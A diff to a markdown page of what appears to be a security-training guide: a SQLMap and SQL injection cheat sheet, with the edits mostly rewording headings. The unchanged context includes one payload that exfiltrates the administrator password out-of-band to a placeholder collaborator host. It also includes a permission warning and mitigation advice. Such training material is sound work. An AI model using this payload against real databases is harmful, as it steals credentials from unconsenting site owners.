@@ -6,17 +6,19 @@
 
 This is your cheat drawer. You already know the idea from the previous page, so here are the commands, ready to copy. Take what you need and close the drawer gently.
 
-**On this page:** [What it is](#what-it-is) · [Impact](#impact) · [SQLMap commands](#sqlmap-commands) · [Basic SQL](#basic-sql) · [UNION-based](#union-based) · [Login and test payloads](#login-and-test-payloads) · [Current user and privileges (MySQL)](#current-user-and-privileges-mysql) · [Read and write files (MySQL)](#read-and-write-files-mysql) · [Blind SQLi](#blind-sqli) · [Mitigation](#mitigation)
+**On this page:** [So, what is it?](#so-what-is-it) · [Impact: why should you care?](#impact-why-should-you-care) · [SQLMap commands](#sqlmap-commands) · [Basic SQL](#basic-sql) · [UNION-based](#union-based) · [Login and test payloads](#login-and-test-payloads) · [Current user and privileges (MySQL)](#current-user-and-privileges-mysql) · [Read and write files (MySQL)](#read-and-write-files-mysql) · [Blind SQLi](#blind-sqli) · [Mitigation: how do we fix it?](#mitigation-how-do-we-fix-it)
 
 For the explanation, start with [SQL injection](08-sql-injection.md).
 
 > Use these only with permission. High `--level` and `--risk` values and `OR` payloads can change data or slow down a live system.
 
-## What it is
+## So, what is it?
 
 SQLMap is a free tool that finds SQL injection and reads the database for you. This page also lists manual payloads, for when you want to do it by hand.
 
-## Impact
+## Impact: why should you care?
+
+A quick word before you run anything:
 
 The impact is the same as for [SQL injection](08-sql-injection.md). The tool itself can also cause harm: it sends many requests, and some payloads can change data. Start with low settings.
 
@@ -314,7 +316,9 @@ Send the password as part of the domain name:
 '+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//'||(SELECT+password+FROM+users+WHERE+username%3d'administrator')||'.YOUR-COLLABORATOR/">+%25remote%3b]>'),'/l')+FROM+dual--
 ```
 
-## Mitigation
+## Mitigation: how do we fix it?
+
+You've seen what the tool can do. Now make it fail:
 
 - Use prepared statements. They stop nearly everything on this page.
 - Give the database account only the rights it needs, and never `FILE` or admin rights.
@@ -322,5 +326,9 @@ Send the password as part of the domain name:
 - Limit request rates and alert on unusual ones, such as many quotes or `UNION` keywords.
 
 ---
+
+### Before you go
+
+Found your command? Great. Come back whenever you forget one. I always do.
 
 Previous: [SQL injection](08-sql-injection.md) | Next: [NoSQL injection](10-nosql-injection.md)
